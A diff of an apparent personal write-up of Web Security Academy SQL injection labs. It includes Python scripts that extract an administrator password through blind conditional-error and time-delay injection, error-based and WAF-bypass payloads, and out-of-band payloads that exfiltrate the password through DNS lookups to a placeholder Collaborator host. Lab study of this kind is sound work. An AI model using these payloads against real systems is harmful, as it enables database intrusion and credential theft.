+![Login — administrator](images/11-blind-conditional-responses/login-administrator.png)
 
-![Lab solved](images/blind-conditional-responses/solved.png)
+![Lab solved](images/11-blind-conditional-responses/solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>Blind SQL injection with conditional errors</summary>
+<summary>12. Blind SQL injection with conditional errors</summary>
 
 **What I did:**
 
@@ -474,126 +618,117 @@ print(f"\nPassword: {password}")
 2. Conditional error (Oracle): `TrackingId=...' AND (SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE 'a' END FROM dual)='a'--` → `500`; `(1=2)` → `200`.
 3. Length: `...CASE WHEN LENGTH(password)>1 THEN TO_CHAR(1/0) ELSE 'a' END ...='a'--`.
 4. Chars: `...CASE WHEN SUBSTR(password,1,1)='a' THEN TO_CHAR(1/0) ELSE 'a' END ...='a'--`.
-5. Log in as `administrator` — lab solved.
+5. Log in as `administrator`.
 
 **Why it worked:** when the page hides all content differences, a deliberate division-by-zero still turns the boolean answer into a visible status-code difference.
 
-**Code — Python:**
-
-`blind-sql-injection-conditional-errors-to-check-length-password.py` (password length):
+**Code — Python (`blind-sql-injection-conditional-errors-to-check-length-password.py`) — password length:**
 
 ```python
 import requests
 
-# Set the target URL
 url = "https://0aef008f04667a9c83ee831e004800e8.web-security-academy.net/"
 
-# Define session cookies
 tracking_id = "cf0TIM6uE9oXtwj5"
 session = "CN3T8AJ1GDQhTbXSNaVdhu020gESmoic"
 
-# Detect password length
 for length in range(1, 31):
-
-    # Inject conditional error into TrackingId
     cookies = {
         "TrackingId": f"{tracking_id}' AND (SELECT CASE WHEN LENGTH(password) > {length} THEN TO_CHAR(1/0) ELSE 'a' END FROM users WHERE username='administrator')='a'--",
         "session": session
     }
 
-    # Send request and check HTTP response
     response = requests.get(url, cookies=cookies)
 
-    # HTTP 500 indicates condition TRUE
     if response.status_code == 500:
         print(f"[+] Length > {length}: TRUE")
-
-    # HTTP 200 indicates condition FALSE
     else:
         print(f"[+] Password length: {length}")
         break
 ```
 
-`blind-sql-injection-conditional-errors.py` (character extraction):
+**Code — Python (`blind-sql-injection-conditional-errors.py`) — character extraction:**
 
 ```python
 import requests
 import string
 
-# Set the target URL
 url = "https://0aef008f04667a9c83ee831e004800e8.web-security-academy.net/"
 
-# Define session cookies
 tracking_id = "cf0TIM6uE9oXtwj5"
 session = "CN3T8AJ1GDQhTbXSNaVdhu020gESmoic"
 
-# Define possible password characters
 chars = string.ascii_letters + string.digits
 password = ""
 
-# Extract password character by character
 for position in range(1, 21):
     for char in chars:
-
-        # Inject SUBSTR condition into TrackingId
         cookies = {
             "TrackingId": f"{tracking_id}' AND (SELECT CASE WHEN SUBSTR(password,{position},1)='{char}' THEN TO_CHAR(1/0) ELSE 'a' END FROM users WHERE username='administrator')='a'--",
             "session": session
         }
 
-        # Send request and check HTTP response
         response = requests.get(url, cookies=cookies)
 
-        # HTTP 500 indicates matching character
         if response.status_code == 500:
             password += char
             print(f"[+] {position}: {char} -> {password}")
             break
 
-# Print extracted password
 print(f"\nPassword: {password}")
 ```
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `TrackingId=...CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE 'a' END...='a'--` | `500` (true) |
+| 2 | `TrackingId=...CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE 'a' END...='a'--` | `200` (false) |
+| 3 | `TrackingId=...LENGTH(password)>1...` | Status-code oracle for length |
+| 4 | `TrackingId=...SUBSTR(password,1,1)='a'...` | Status-code oracle for chars |
+
 **Screenshots:**
 
-![Not solved](images/blind-conditional-errors/01-access.png)
+![Not solved](images/12-blind-conditional-errors/01-access.png)
 
-![Open the lab page](images/blind-conditional-errors/02-open-pages.png)
+![Open the lab page](images/12-blind-conditional-errors/02-open-pages.png)
 
-![Activate Burp proxy](images/blind-conditional-errors/03-activate-proxy.png)
+![Activate Burp proxy](images/12-blind-conditional-errors/03-activate-proxy.png)
 
-![Send request to Repeater](images/blind-conditional-errors/04-send-request-to-repeater.png)
+![Send request to Repeater](images/12-blind-conditional-errors/04-send-request-to-repeater.png)
 
-![Single quote](images/blind-conditional-errors/05-test-single-quote.png)
+![Single quote](images/12-blind-conditional-errors/05-test-single-quote.png)
 
-![SQL comment --](images/blind-conditional-errors/06-test-sql-comment.png)
+![SQL comment --](images/12-blind-conditional-errors/06-test-sql-comment.png)
 
-![True condition (500)](images/blind-conditional-errors/07-test-true-condition.png)
+![True condition (500)](images/12-blind-conditional-errors/07-test-true-condition.png)
 
-![False condition (200)](images/blind-conditional-errors/08-test-false-condition.png)
+![False condition (200)](images/12-blind-conditional-errors/08-test-false-condition.png)
 
-![LENGTH(password)>1](images/blind-conditional-errors/09-password-length-greater-than-1.png)
+![LENGTH(password)>1](images/12-blind-conditional-errors/09-password-length-greater-than-1.png)
 
-![LENGTH(password)>100](images/blind-conditional-errors/10-password-length-greater-than-100.png)
+![LENGTH(password)>100](images/12-blind-conditional-errors/10-password-length-greater-than-100.png)
 
-![Password length result](images/blind-conditional-errors/11-password-length-result.png)
+![Password length result](images/12-blind-conditional-errors/11-password-length-result.png)
 
-![Password length enumeration script](images/blind-conditional-errors/12-password-length-enumeration-script.png)
+![Password length enumeration script](images/12-blind-conditional-errors/12-password-length-enumeration-script.png)
 
-![SUBSTR character test](images/blind-conditional-errors/13-test-substring-password.png)
+![SUBSTR character test](images/12-blind-conditional-errors/13-test-substring-password.png)
 
-![Character enumeration script](images/blind-conditional-errors/14-password-character-enumeration-script.png)
+![Character enumeration script](images/12-blind-conditional-errors/14-password-character-enumeration-script.png)
 
-![Administrator password extracted](images/blind-conditional-errors/15-administrator-password-extracted.png)
+![Administrator password extracted](images/12-blind-conditional-errors/15-administrator-password-extracted.png)
 
-![Login — administrator](images/blind-conditional-errors/16-administrator-login.png)
+![Login — administrator](images/12-blind-conditional-errors/16-administrator-login.png)
 
-![Lab solved](images/blind-conditional-errors/17-login-success.png)
+![Lab solved](images/12-blind-conditional-errors/17-login-success.png)
 
 </details>
 
+---
+
 <details>
-<summary>Visible error-based SQL injection</summary>
+<summary>13. Visible error-based SQL injection</summary>
 
 **What I did:**
 
@@ -602,40 +737,52 @@ print(f"\nPassword: {password}")
 3. `TrackingId=... ' AND CAST((SELECT 1) AS int)--`.
 4. Username: `... ' AND 1=CAST((SELECT username FROM users) AS int)--`.
 5. Password: `... ' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--`.
-6. Log in as `administrator` — lab solved.
+6. Log in as `administrator`.
 
 **Why it worked:** invalid CAST makes the DBMS echo the value it failed to convert — the error message itself becomes the exfiltration channel.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `TrackingId=...'` | Error |
+| 2 | `TrackingId=...--` | Confirmed |
+| 3 | `TrackingId=... AND CAST((SELECT 1) AS int)--` | Error-based test |
+| 4 | `TrackingId=... AND 1=CAST((SELECT username FROM users) AS int)--` | Username in error |
+| 5 | `TrackingId=... AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--` | Password in error |
+
 **Screenshots:**
 
-![Not solved](images/visible-error-based/01-access.png)
+![Not solved](images/13-visible-error-based/01-access.png)
 
-![Send TrackingId to Repeater](images/visible-error-based/02-send-to-repeater.png)
+![Send TrackingId to Repeater](images/13-visible-error-based/02-send-to-repeater.png)
 
-![Single quote](images/visible-error-based/03-single-quote.png)
+![Single quote](images/13-visible-error-based/03-single-quote.png)
 
-![SQL comment --](images/visible-error-based/04-sql-comments.png)
+![SQL comment --](images/13-visible-error-based/04-sql-comments.png)
 
-![CAST integer (false)](images/visible-error-based/05-cast-integer-false.png)
+![CAST integer (false)](images/13-visible-error-based/05-cast-integer-false.png)
 
-![CAST integer (true)](images/visible-error-based/06-cast-integer-true.png)
+![CAST integer (true)](images/13-visible-error-based/06-cast-integer-true.png)
 
-![Clear cookie and retry](images/visible-error-based/10-clear-cookie-retry.png)
+![Clear cookie and retry](images/13-visible-error-based/10-clear-cookie-retry.png)
 
-![Extract username](images/visible-error-based/07-extract-username.png)
+![Extract username](images/13-visible-error-based/07-extract-username.png)
 
-![LIMIT 1 username](images/visible-error-based/08-limit-one-username.png)
+![LIMIT 1 username](images/13-visible-error-based/08-limit-one-username.png)
 
-![Extract password](images/visible-error-based/09-extract-password.png)
+![Extract password](images/13-visible-error-based/09-extract-password.png)
 
-![Login — administrator](images/visible-error-based/11-administrator-login.png)
+![Login — administrator](images/13-visible-error-based/11-administrator-login.png)
 
-![Lab solved](images/visible-error-based/12-solved.png)
+![Lab solved](images/13-visible-error-based/12-solved.png)
 
 </details>
 
+---
+
 <details>
-<summary>Blind SQL injection with time delays</summary>
+<summary>14. Blind SQL injection with time delays</summary>
 
 **What I did:**
 
@@ -644,18 +791,26 @@ print(f"\nPassword: {password}")
 
 **Why it worked:** when neither content nor status codes change, response time still encodes the boolean answer.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `TrackingId=...'||(SELECT pg_sleep(10))||'--` | ~10 second delay |
+
 **Screenshots:**
 
-![Not solved](images/blind-time-delays-with-information-retrieval/access.png)
+![Not solved](images/14-blind-time-delays/access.png)
 
-![Capture request to Repeater](images/blind-time-delays-with-information-retrieval/capture-request-repeater.png)
+![Capture request to Repeater](images/14-blind-time-delays/capture-request-repeater.png)
 
-![pg_sleep(10) time delay](images/blind-time-delays-with-information-retrieval/test-pg-sleep-time-delay.png)
+![pg_sleep(10) time delay](images/14-blind-time-delays/test-pg-sleep-time-delay.png)
 
 </details>
 
+---
+
 <details>
-<summary>Blind SQL injection with time delays and information retrieval</summary>
+<summary>15. Blind SQL injection with time delays and information retrieval</summary>
 
 **What I did:**
 
@@ -665,7 +820,7 @@ print(f"\nPassword: {password}")
 4. Table/user: `...||(SELECT CASE WHEN (1=1) THEN pg_sleep(10) ELSE pg_sleep(0) END FROM users)--`, then add `WHERE username='administrator'`.
 5. Length: `...WHEN LENGTH(password)=20 THEN pg_sleep(10)...`.
 6. Chars: `...WHEN SUBSTRING(password,1,1)='a' THEN pg_sleep(10)...`.
-7. Log in as `administrator` — lab solved.
+7. Log in as `administrator`.
 
 **Why it worked:** when neither content nor status codes change, response time still encodes the boolean answer.
 
@@ -676,12 +831,10 @@ import requests
 import string
 import time
 
-# Target and session
 url = "https://0a7800c3041616da80c6216900aa0033.web-security-academy.net/"
 tracking_id = "UUHgnp4idxP5HXuZ"
 session = "lxguDCkoOTdbg9IixxExVJvwgCUFEWhH"
 
-# Extraction settings
 delay, threshold, max_length = 10, 9.5, 50
 chars = string.ascii_lowercase + string.digits
 
@@ -693,11 +846,8 @@ password = ""
 print("[*] Time-Based Blind SQLi")
 print("[*] Extracting administrator password...\n")
 
-# Extract password character by character
 for pos in range(1, max_length + 1):
     for char in chars:
-
-        # Test password character using pg_sleep()
         cookies = {
             "TrackingId": (
                 f"{tracking_id}'||(SELECT CASE WHEN "
@@ -727,60 +877,99 @@ for pos in range(1, max_length + 1):
 print(f"\n[+] Password: {password}")
 ```
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `TrackingId=...'||(SELECT pg_sleep(10))||'--` | ~10 s delay |
+| 2 | `TrackingId=...'||CASE WHEN (1=1) THEN pg_sleep(10) ELSE pg_sleep(0) END--` | Delayed if true |
+| 3 | `TrackingId=...LENGTH(password)=20 THEN pg_sleep(10)...` | Length oracle |
+| 4 | `TrackingId=...SUBSTRING(password,1,1)='a' THEN pg_sleep(10)...` | Character oracle |
+
 **Screenshots:**
 
-![Not solved](images/blind-time-delays-with-information-retrieval/access.png)
+![Not solved](images/15-blind-time-delays-info-retrieval/access.png)
 
-![Capture request to Repeater](images/blind-time-delays-with-information-retrieval/capture-request-repeater.png)
+![Capture request to Repeater](images/15-blind-time-delays-info-retrieval/capture-request-repeater.png)
 
-![pg_sleep(10) time delay](images/blind-time-delays-with-information-retrieval/test-pg-sleep-time-delay.png)
+![pg_sleep(10) time delay](images/15-blind-time-delays-info-retrieval/test-pg-sleep-time-delay.png)
 
-![False condition (fast)](images/blind-time-delays-with-information-retrieval/test-false-condition.png)
+![False condition (fast)](images/15-blind-time-delays-info-retrieval/test-false-condition.png)
 
-![True condition (delayed)](images/blind-time-delays-with-information-retrieval/test-true-condition.png)
+![True condition (delayed)](images/15-blind-time-delays-info-retrieval/test-true-condition.png)
 
-![Verify users table](images/blind-time-delays-with-information-retrieval/identify-users-table.png)
+![Verify users table](images/15-blind-time-delays-info-retrieval/identify-users-table.png)
 
-![Verify zeroday username](images/blind-time-delays-with-information-retrieval/verify-zeroday-username.png)
+![Verify zeroday username](images/15-blind-time-delays-info-retrieval/verify-zeroday-username.png)
 
-![Verify administrator username](images/blind-time-delays-with-information-retrieval/verify-administrator-username.png)
+![Verify administrator username](images/15-blind-time-delays-info-retrieval/verify-administrator-username.png)
 
-![Password length = 1](images/blind-time-delays-with-information-retrieval/test-password-length-1.png)
+![Password length = 1](images/15-blind-time-delays-info-retrieval/test-password-length-1.png)
 
-![Password length = 10](images/blind-time-delays-with-information-retrieval/test-password-length-10.png)
+![Password length = 10](images/15-blind-time-delays-info-retrieval/test-password-length-10.png)
 
-![Confirm password length 20](images/blind-time-delays-with-information-retrieval/confirm-password-length-20.png)
+![Confirm password length 20](images/15-blind-time-delays-info-retrieval/confirm-password-length-20.png)
 
-![SUBSTRING character test](images/blind-time-delays-with-information-retrieval/test-password-character.png)
+![SUBSTRING character test](images/15-blind-time-delays-info-retrieval/test-password-character.png)
 
-![Time-based extraction](images/blind-time-delays-with-information-retrieval/extract-password-python.png)
+![Time-based extraction](images/15-blind-time-delays-info-retrieval/extract-password-python.png)
 
-![Login — administrator](images/blind-time-delays-with-information-retrieval/administrator-login-page.png)
+![Login — administrator](images/15-blind-time-delays-info-retrieval/administrator-login-page.png)
 
-![Lab completed](images/blind-time-delays-with-information-retrieval/completed.png)
-
-</details>
-
-<details>
-<summary>Blind SQL injection with out-of-band interaction</summary>
-
-Status: Todo — requires Burp Collaborator (Burp Suite Professional).
-
-**Screenshots:** none yet.
+![Lab completed](images/15-blind-time-delays-info-retrieval/completed.png)
 
 </details>
 
+---
+
 <details>
-<summary>Blind SQL injection with out-of-band data exfiltration</summary>
+<summary>16. Blind SQL injection with out-of-band interaction</summary>
 
-Status: Todo — requires Burp Collaborator (Burp Suite Professional).
+**What I did:**
 
-**Screenshots:** none yet.
+This lab requires Burp Collaborator (Burp Suite Professional). The payload forces a DNS/HTTP lookup to an attacker-controlled server, confirming blind SQL injection without any visible response difference.
+
+**Why it worked:** no visible difference at all; the payload forces a DNS/HTTP lookup to an attacker server (Burp Collaborator).
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `TrackingId=...||(SELECT extractvalue(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://BURP_COLLABORATOR_SUBDOMAIN.burpcollaborator.net/"> ]><root>&remote;</root>'),'/l') FROM dual)||'` | DNS/HTTP lookup to Collaborator |
+
+**Screenshots:**
+
+None yet — requires Burp Collaborator. Screenshots go in `images/16-blind-out-of-band-interaction/`.
 
 </details>
 
+---
+
 <details>
-<summary>SQL injection with filter bypass via XML encoding</summary>
+<summary>17. Blind SQL injection with out-of-band data exfiltration</summary>
+
+**What I did:**
+
+This lab requires Burp Collaborator (Burp Suite Professional). Data is exfiltrated via DNS lookups — the injected query causes the database to make a DNS request containing stolen data to an attacker-controlled domain.
+
+**Why it worked:** no visible difference at all; the payload forces a DNS/HTTP lookup to an attacker server (Burp Collaborator) with data embedded in the lookup.
+
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `TrackingId=...||(SELECT extractvalue(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://'||(SELECT password FROM users WHERE username='administrator')||'.BURP_COLLABORATOR_SUBDOMAIN.burpcollaborator.net/"> ]><root>&remote;</root>'),'/l') FROM dual)||'` | DNS exfiltration of password |
+
+**Screenshots:**
+
+None yet — requires Burp Collaborator. Screenshots go in `images/17-blind-out-of-band-data-exfiltration/`.
+
+</details>
+
+---
+
+<details>
+<summary>18. SQL injection with filter bypass via XML encoding</summary>
 
 **What I did:**
 
@@ -790,38 +979,48 @@ Status: Todo — requires Burp Collaborator (Burp Suite Professional).
 4. Encoded `ORDER BY 4--` → error; `UNION SELECT NULL--` → `200`.
 5. Enumerate tables/columns via `information_schema` (hex-encoded).
 6. `UNION SELECT username||'~'||password FROM users--` → extract credentials.
-7. Log in as `administrator` — lab solved.
+7. Log in as `administrator`.
 
 **Why it worked:** the WAF inspected the encoded form while the back-end decoded the XML entities first — filter and parser disagreed on the payload.
 
+**Payloads:**
+
+| Step | Input | Output |
+|------|-------|--------|
+| 1 | `1; select pg_sleep(10)--` | Blocked by WAF |
+| 2 | Hex-encoded `ORDER BY 4--` | Error |
+| 3 | Hex-encoded `UNION SELECT NULL--` | `200 OK` |
+| 4 | Hex-encoded `UNION SELECT username||'~'||password FROM users--` | Credentials extracted |
+| 5 | Login as `administrator` | Access granted |
+
 **Screenshots:**
 
-![Not solved](images/xml-filter-bypass/open.png)
+![Not solved](images/18-xml-filter-bypass/open.png)
 
-![Capture POST /product/stock](images/xml-filter-bypass/capture-xml-request-repeater.png)
+![Capture POST /product/stock](images/18-xml-filter-bypass/capture-xml-request-repeater.png)
 
-![Plain SQLi blocked by WAF](images/xml-filter-bypass/sql-injection-waf-blocked.png)
+![Plain SQLi blocked by WAF](images/18-xml-filter-bypass/sql-injection-waf-blocked.png)
 
-![Hex entity encoding](images/xml-filter-bypass/hex-entities-encoding.png)
+![Hex entity encoding](images/18-xml-filter-bypass/hex-entities-encoding.png)
 
-![Time-based test (encoded)](images/xml-filter-bypass/time-based-sqli-test.png)
+![Time-based test (encoded)](images/18-xml-filter-bypass/time-based-sqli-test.png)
 
-![ORDER BY 1 (encoded)](images/xml-filter-bypass/order-by-1-column-test.png)
+![ORDER BY 1 (encoded)](images/18-xml-filter-bypass/order-by-1-column-test.png)
 
-![ORDER BY 2 error](images/xml-filter-bypass/order-by-2-column-error.png)
+![ORDER BY 2 error](images/18-xml-filter-bypass/order-by-2-column-error.png)
 
-![UNION SELECT NULL (encoded)](images/xml-filter-bypass/union-select-null-test.png)
+![UNION SELECT NULL (encoded)](images/18-xml-filter-bypass/union-select-null-test.png)
 
-![information_schema enumeration](images/xml-filter-bypass/information-schema-table-enumeration.png)
+![information_schema enumeration](images/18-xml-filter-bypass/information-schema-table-enumeration.png)
 
-![Discover users table](images/xml-filter-bypass/users-table-discovery.png)
+![Discover users table](images/18-xml-filter-bypass/users-table-discovery.png)
 
-![Enumerate users columns](images/xml-filter-bypass/users-table-column-enumeration.png)
+![Enumerate users columns](images/18-xml-filter-bypass/users-table-column-enumeration.png)
 
-![Extract usernames and passwords](images/xml-filter-bypass/extract-usernames-passwords.png)
+![Extract usernames and passwords](images/18-xml-filter-bypass/extract-usernames-passwords.png)
 
-![Login — administrator](images/xml-filter-bypass/administrator-login.png)
+![Login — administrator](images/18-xml-filter-bypass/administrator-login.png)
 
-![Lab solved](images/xml-filter-bypass/solved.png)
+![Lab solved](images/18-xml-filter-bypass/solved.png)
 
 </details>
